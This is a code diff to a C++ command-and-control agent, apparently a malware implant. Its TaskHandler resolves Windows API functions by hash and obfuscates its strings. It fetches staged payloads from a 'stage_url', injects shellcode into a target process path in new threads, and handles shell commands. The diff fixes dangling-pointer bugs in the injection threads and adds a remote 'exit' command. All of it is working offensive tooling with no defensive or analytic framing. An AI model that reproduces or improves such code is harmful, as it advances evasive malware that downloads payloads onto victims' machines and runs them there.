@@ -111,7 +111,6 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL,false);
         if(!k32) return false;
         pCreateThread         MyCreateThread         = (pCreateThread)        GetExportByHash(k32, H_CREATETHREAD);
-        pWaitForSingleObject  MyWaitForSingleObject  = (pWaitForSingleObject) GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
         pCloseHandle          MyCloseHandle          = (pCloseHandle)         GetExportByHash(k32, H_CLOSEHANDLE);
 
     if (task.contains(MyString(AY_OBFUSCATE("stage_url")))) {
@@ -146,8 +145,8 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
 
         MyWString path1 =  cfg.pathToInject;
         ThreadConfig* tcfg1 = new ThreadConfig();
-        tcfg1->shellcode = &sc.shellcode;
-        tcfg1->targetPath = &path1;
+        tcfg1->shellcode  = sc.shellcode;
+        tcfg1->targetPath = path1;
         HANDLE h1 = MyCreateThread(nullptr, 0, PayloadThread, tcfg1, 0, nullptr);
         if(!h1){
             delete tcfg1;
@@ -184,8 +183,8 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
 
         MyWString path = cfg.pathToInject;
         ThreadConfig* tcfg = new ThreadConfig();
-        tcfg->shellcode = &shellcode;
-        tcfg->targetPath = &path;
+        tcfg->shellcode  = shellcode;
+        tcfg->targetPath = path;
         HANDLE h = MyCreateThread(nullptr, 0, PayloadThread, tcfg, 0, nullptr);
         if(!h){
             delete tcfg;
@@ -235,7 +234,13 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         ReportResult(cfg, MyString(AY_OBFUSCATE("shell: unknown action")));
         return true;
     }
-
+    if (task.contains(MyString(AY_OBFUSCATE("exit")))) {
+        if (task.value(AY_OBFUSCATE("exit"), false)) {
+            ReportResult(cfg, MyString(AY_OBFUSCATE("exit: stopping")));
+            SetRunning(FALSE);
+            return true;
+        }
+}
     return false;
 }
 
